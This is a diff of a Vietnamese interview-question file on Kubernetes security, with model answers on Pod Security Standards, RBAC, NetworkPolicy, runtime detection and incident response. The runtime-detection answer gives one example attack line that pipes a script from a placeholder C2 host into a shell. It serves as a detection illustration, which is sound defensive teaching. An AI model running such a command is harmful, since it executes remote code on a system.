+            * `privileged: true`: Mở gần như toàn bộ Linux capabilities và quyền truy cập thiết bị `/dev/*` của host — attacker thoát container chỉ bằng 1 lệnh `mount` ổ đĩa host.
+            * `hostPath`: Cho phép đọc/ghi file nhạy cảm trên node (như `/var/run/docker.sock`, `/etc/kubernetes/pki`, `/var/log` hoặc kubelet credentials).
+            * `hostNetwork` / `hostPID` / `hostIPC`: Cho phép nghe lén traffic các Pod khác trên node, đọc biến môi trường `/proc/<pid>/environ` hoặc gửi tín hiệu tới tiến trình của hệ thống chủ.
+
+          | Cấp độ PSS | Mức độ kiểm soát | Đối tượng áp dụng |
+          | :--- | :--- | :--- |
+          | **Privileged** | Không giới hạn, cho phép leo thang đặc quyền | Chỉ dành cho thành phần hạ tầng cốt lõi (CNI plugin, CSI storage driver, eBPF agent) ở namespace riêng biệt |
+          | **Baseline** | Chặn các lỗ hổng leo thang phổ biến (`privileged`, `hostPath`, `hostNetwork`, `hostPID`, `hostIPC`) | Mức tối thiểu cho toàn bộ namespace ứng dụng thông thường |
+          | **Restricted** | Ép đầy đủ chuẩn gia cố (`runAsNonRoot`, `drop: ALL`, `allowPrivilegeEscalation: false`, seccomp `RuntimeDefault`) | **Chuẩn bắt buộc cho workload production và dữ liệu nhạy cảm** |
+
+          ### 3. Ví dụ minh họa
+
+          Gắn nhãn Pod Security Admission ở mức namespace để kiểm tra dần mà không gây gián đoạn đột ngột, rồi chuyển sang chặn cứng:
+
+          ```yaml
+          apiVersion: v1
+          kind: Namespace
+          metadata:
+            name: payments-prod
+            labels:
+              pod-security.kubernetes.io/enforce: restricted
+              pod-security.kubernetes.io/enforce-version: latest
+              pod-security.kubernetes.io/audit: restricted
+              pod-security.kubernetes.io/warn: restricted
+          ```
+
+          Nếu một daemon giám sát thực sự cần `hostPath` (ví dụ `/var/log` chỉ đọc), dùng **Kyverno PolicyException** giới hạn đúng `ServiceAccount` + `readOnly: true` + `allowedPaths`, thay vì hạ cả namespace xuống `privileged`.
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Lộ trình triển khai tránh làm sập hệ thống hiện tại:** Với cluster đang chạy sẵn nhiều workload cũ, bật `audit` và `warn` trước trong CI/cluster để thu thập danh sách vi phạm từ audit log rồi sửa từng Deployment trước khi bật `enforce: restricted`.
+          * **Giới hạn của PSA built-in:** Pod Security Admission chỉ cấu hình theo **cấp độ cả Namespace** (khó ngoại lệ cho từng Pod riêng lẻ hay chỉ định chính xác thư mục `/var/log` được phép mount); do đó thực tế sản xuất thường kết hợp PSA làm chốt chặn nền với **Kyverno / OPA Gatekeeper** để viết policy chi tiết theo workload.
         readmeRelated:
           anchorList: []
       - index: 2
         question: "Bạn thiết kế quyền của service account và kết nối mạng cho các Pod Kubernetes ra sao để một workload bị xâm nhập khó truy cập bí mật, API hoặc dịch vụ nội bộ không cần thiết?"
         knowledge: "Nguyên tắc phân tách và giới hạn quyền định danh Pod trên Kubernetes: tạo ServiceAccount riêng cho từng workload, tắt automountServiceAccountToken khi không gọi Kubernetes API và ràng buộc RBAC theo quyền tối thiểu thay vì quyền cụm rộng; kết hợp NetworkPolicy mặc định chặn tất cả (default-deny ingress/egress) để giới hạn giao tiếp theo từng namespace/label và chặn truy cập metadata service không cần thiết."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Để ngăn kẻ tấn công di chuyển ngang (*lateral movement*) từ một Pod bị xâm nhập sang Kubernetes API hay các microservice khác, cần kết hợp **cô lập định danh** (ServiceAccount riêng cho từng service, tắt `automountServiceAccountToken` nếu không dùng K8s API, RBAC tối thiểu) và **phân đoạn mạng (micro-segmentation)** bằng `NetworkPolicy` theo mô hình **Default-Deny**.
+
+          ### 2. Hai trụ cột phòng vệ: IAM (ServiceAccount/RBAC) & Mạng (NetworkPolicy)
+
+          | Trụ cột | Cấu hình mặc định (Rủi ro) | Thiết kế chuẩn bảo mật (Least Privilege) |
+          | :--- | :--- | :--- |
+          | **ServiceAccount & Token** | Dùng `default` ServiceAccount chung; kubelet tự động mount token JWT vào `/var/run/secrets/...` cho mọi Pod | Tạo ServiceAccount riêng cho từng app; đặt `automountServiceAccountToken: false` ở cả ServiceAccount và Pod nếu ứng dụng không gọi Kubernetes API |
+          | **RBAC Authorization** | Cấp `ClusterRoleBinding` hoặc quyền đọc toàn cụm (`get/list secrets` trên `*`) | Dùng `Role` giới hạn trong đúng 1 Namespace, chỉ định rõ `resourceNames` khi cần đọc Secret/ConfigMap cụ thể |
+          | **NetworkPolicy (L3/L4)** | Kubernetes mặc định **cho phép mọi Pod nói chuyện tự do** với nhau và gọi ra Internet/Cloud Metadata (`169.254.169.254`) | Áp dụng **Default-Deny Ingress + Egress** cho namespace, sau đó chỉ mở đúng cổng (allowlist) cho DNS, service đích và DB cần thiết |
+
+          ### 3. Ví dụ minh họa
+
+          Tắt tự động gắn token K8s API cho web app thông thường và áp dụng `NetworkPolicy` chặn toàn bộ lưu lượng ra vào mặc định:
+
+          ```yaml
+          apiVersion: v1
+          kind: ServiceAccount
+          metadata:
+            name: checkout-api-sa
+            namespace: payments
+          automountServiceAccountToken: false
+          ---
+          apiVersion: networking.k8s.io/v1
+          kind: NetworkPolicy
+          metadata:
+            name: default-deny-all
+            namespace: payments
+          spec:
+            podSelector: {}
+            policyTypes: ["Ingress", "Egress"]
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Bẫy quên mở cổng DNS (`UDP/TCP 53`) khi bật Default-Deny Egress:** Ngay khi áp `default-deny-all` cho Egress, mọi Pod sẽ mất khả năng phân giải tên miền (`kube-dns`/`CoreDNS`) — cần luôn tạo kèm một rule `NetworkPolicy` cho phép Egress port `53` tới `kube-system` (`k8s-app: kube-dns`).
+          * **Chặn Cloud Instance Metadata (`169.254.169.254/32`):** Trên AWS/GCP/Azure, một lỗ hổng SSRF trong Pod có thể lợi dụng địa chỉ metadata của node để đánh cắp IAM Role của cả worker node; bắt buộc chặn `169.254.169.254/32` trong Egress `NetworkPolicy` (hoặc ép dùng IMDSv2 hop-limit = 1 kết hợp IRSA/Workload Identity).
         readmeRelated:
           anchorList: []
   - groupID: 4
@@ -74,12 +437,81 @@ interviewQuestion:
       - index: 0
         question: "Nếu hệ thống giám sát runtime phát hiện container bất ngờ chạy shell, tạo kết nối lạ hoặc thay đổi tệp nhạy cảm, bạn sẽ điều tra tín hiệu và phân biệt hành vi hợp lệ với dấu hiệu tấn công như thế nào?"
         knowledge: "Cơ chế giám sát runtime dựa trên kernel/eBPF (như Falco, Tetragon) thu thập syscall, tiến trình sinh mới (process lineage), thay đổi tệp và kết nối mạng ra ngoài; phương pháp đối chiếu với baseline hành vi bình thường của image bất biến (drift detection), loại trừ tác vụ vận hành hợp lệ (liveness probe, kubectl exec có kiểm soát) và đối chiếu log/audit của orchestrator để xác thực dấu hiệu xâm nhập."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Khi công cụ giám sát kernel/eBPF (như **Falco** hoặc **Tetragon**) phát cảnh báo có shell lạ, ghi tệp hệ thống hay kết nối ra ngoài, nguyên tắc điều tra là **dựng lại cây tiến trình (*process lineage*)**, **đối chiếu với baseline bất biến của container (*drift detection*)** và **khớp chéo với Kubernetes Audit Log** để phân biệt thao tác vận hành hợp lệ với dấu hiệu xâm nhập thực sự.
+
+          ### 2. Quy trình phân tích tín hiệu & Phân biệt Hợp lệ vs. Tấn công
+
+          * **Ba nguồn dữ liệu cần khớp chéo (Correlation):**
+            1. **Syscall / eBPF Telemetry (Falco/Tetragon):** Tiến trình cha (`ppid` → `pid`), dòng lệnh (`cmdline`), UID, file path bị sửa, IP/port đích và DNS query ngay trước đó.
+            2. **Container Image Baseline (Drift Check):** Image vốn chỉ chứa binary `/app/server` trên filesystem bất biến; bất kỳ binary mới xuất hiện ở `/tmp` hoặc `/dev/shm` (*container drift*) đều là bất thường nghiêm trọng.
+            3. **Kubernetes Audit Log & Orchestrator Events:** Kiểm tra xem tại đúng thời điểm đó có kỹ sư được cấp quyền chạy `kubectl exec` vào Pod hay chỉ là tác vụ `livenessProbe`/`cronjob` định kỳ hay không.
+
+          | Tín hiệu cảnh báo | Dấu hiệu hành vi hợp lệ (False Positive) | Dấu hiệu tấn công rõ ràng (True Positive) |
+          | :--- | :--- | :--- |
+          | **Sinh shell (`/bin/sh`, `bash`)** | Tiến trình cha là `containerd-shim` khớp với lệnh **`kubectl exec` có ticket** trong K8s Audit Log, hoặc `livenessProbe` cấu hình chạy script | Tiến trình cha là **web server/Java/Node (`nginx`, `java` → `sh -c`)** mà không có sự kiện `kubectl exec` nào |
+          | **Thay đổi tệp nhạy cảm** | Entrypoint hợp lệ tạo file tạm trong `emptyDir` (`/tmp`) lúc vừa `Pod Start` | Ghi file thực thi vào `/tmp` hoặc sửa `/etc/passwd`, `/etc/ld.so.preload` sau khi Pod đã chạy ổn định |
+          | **Kết nối mạng lạ (Outbound)** | Gọi đúng domain API đối tác / telemetry mới được cấu hình trong bản phát hành | Kết nối tới IP thô không qua DNS, port IRC/reverse-shell, pool đào coin hoặc `169.254.169.254` |
+
+          ### 3. Ví dụ minh họa
+
+          Dấu hiệu nhận diện ngay qua chuỗi tiến trình (*process tree*) trong cảnh báo runtime eBPF:
+
+          ```text
+          Hợp lệ:    containerd-shim ──▶ sh -c /app/healthcheck.sh          (khớp readinessProbe của Pod)
+          Tấn công:  java (PID 1)    ──▶ /bin/sh -c "curl http://<EXAMPLE_C2_IP>/p.sh | sh"  (RCE qua web app)
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Đừng vội tắt rule khi gặp cảnh báo giả do probe hoặc `exec`:** Hãy tinh chỉnh rule (*exception tuning*) theo đúng `proc.pname` hoặc `k8s.audit` thay vì tắt toàn bộ rule phát hiện shell, nếu không sẽ tạo điểm mù cho attacker lợi dụng RCE.
+          * **Lợi thế của eBPF so với agent nằm trong container:** Vì cảm biến eBPF chạy ở **tầng kernel host**, ngay cả khi kẻ tấn công có quyền trong container và xóa log ứng dụng hoặc chạy binary ẩn, mọi syscall `execve`/`connect`/`openat` vẫn bị ghi nhận chính xác ở mức kernel.
         readmeRelated:
           anchorList: []
       - index: 1
         question: "Khi xác định một image đã triển khai bị cài mã độc hoặc registry bị lộ thông tin xác thực, bạn sẽ phối hợp cô lập workload, bảo toàn bằng chứng, thu hồi quyền và triển khai lại từ nguồn tin cậy như thế nào?"
         knowledge: "Quy trình ứng phó sự cố container bảo toàn tính pháp chứng (forensics): cô lập Pod/container bằng NetworkPolicy chặn lưu lượng thay vì xóa ngay làm mất trạng thái bộ nhớ và filesystem tầng overlay; thu thập snapshot, log, danh sách tiến trình và digest image; thu hồi toàn bộ credentials/token/secret bị ảnh hưởng, vá đường ống build/registry và triển khai lại hoàn toàn từ image sạch đã xác minh chữ ký."
-        answer: ""
+        answer: |-
+          ### 1. Trả lời trực diện
+
+          Khi phát hiện container nhiễm mã độc hoặc lộ credentials registry, **không vội `kubectl delete pod`** vì sẽ làm bốc hơi toàn bộ bằng chứng trong RAM và overlay filesystem. Quy trình ứng phó chuẩn gồm 4 pha nối tiếp: **Cô lập mạng (Contain) → Thu thập chứng cứ pháp chứng (Preserve Forensics) → Thu hồi & Vá gốc rễ (Revoke & Eradicate) → Dựng lại hoàn toàn từ nguồn tin cậy (Recover)**.
+
+          ### 2. Quy trình 4 pha ứng phó sự cố Container
+
+          1. **Cô lập tức thời nhưng giữ nguyên trạng thái chạy (Containment):**
+             * Gắn nhãn cô lập (ví dụ `quarantine=true`) kích hoạt **`NetworkPolicy` chặn 100% Ingress/Egress** của Pod bị xâm nhập, và gỡ Pod ra khỏi `Service` selector để ngừng nhận traffic người dùng mà **không kill tiến trình ngay**.
+             * Nếu nghi lộ token registry, bật chế độ **read-only / thu hồi tạm quyền push** trên repository liên quan.
+          2. **Bảo toàn bằng chứng pháp chứng (Forensic Collection):**
+             * Ghi nhận metadata bất biến: tên node, Pod UID, **`imageID` (`@sha256:...`)** thực tế đang chạy, `kubectl logs --previous`.
+             * Trên host node, xuất container filesystem diff (`crictl`/overlay2 upperdir), danh sách tiến trình/socket (`ps`, `ss`/`netstat`), memory dump (nếu cần phân tích fileless malware) và sao lưu K8s Audit Log trước khi dừng container.
+          3. **Thu hồi quyền & Chặn nguồn lây lan (Revoke & Eradicate):**
+             * **Xoay vòng khẩn cấp (Rotate & Revoke)** toàn bộ secrets từng xuất hiện trên Pod đó (DB password, API key, ServiceAccount token) và mọi token/OIDC trust của registry bị lộ.
+             * Dùng Admission Policy **chặn chạy digest image độc hại** trên toàn bộ cluster, kiểm tra lịch sử build/commit/PR trong CI xem mã độc chui vào từ bước nào (dependency, compromised runner hay registry push).
+          4. **Triển khai lại từ nguồn tin cậy (Clean Rebuild & Recovery):**
+             * Khắc phục lỗ hổng ở mã nguồn/pipeline, build lại image sạch trên runner mới, ký **Cosign** + kiểm chứng **SLSA provenance** và quét lại CVE/SBOM trước khi deploy thay thế hoàn toàn các workload cũ.
+
+          ### 3. Ví dụ minh họa
+
+          `NetworkPolicy` cô lập khẩn cấp mọi kết nối ra vào các Pod gắn nhãn `quarantine: "true"` mà vẫn giữ Pod sống để thu thập forensics:
+
+          ```yaml
+          apiVersion: networking.k8s.io/v1
+          kind: NetworkPolicy
+          metadata:
+            name: quarantine-compromised-pods
+            namespace: production
+          spec:
+            podSelector:
+              matchLabels:
+                quarantine: "true"
+            policyTypes: ["Ingress", "Egress"]   # Không khai báo ingress/egress rules -> drop toàn bộ traffic
+          ```
+
+          ### 4. Lưu ý thực tế & bẫy phỏng vấn
+
+          * **Vì sao không dùng `kubectl exec` trực tiếp vào container bị nhiễm để gõ lệnh kiểm tra nếu có lựa chọn ngoài host?** Công cụ `ls`/`ps` bên trong container có thể đã bị attacker thay thế bằng rootkit hoặc làm thay đổi dấu thời gian (`atime`/`mtime`) trên filesystem; ưu tiên thu thập từ **tầng host node / eBPF telemetry** hoặc bản chụp filesystem chỉ đọc.
+          * **Bẫy "chỉ xóa Pod để Deployment tự tạo lại Pod mới":** Nếu image trong registry bị cài mã độc hoặc lỗ hổng RCE trong code vẫn còn, Pod mới sinh ra sẽ tiếp tục chạy đúng image bẩn đó hoặc bị khai thác lại sau vài phút; bắt buộc phải khóa digest xấu và xoay vòng toàn bộ secret đã từng tiếp xúc với Pod cũ.
         readmeRelated:
           anchorList: []
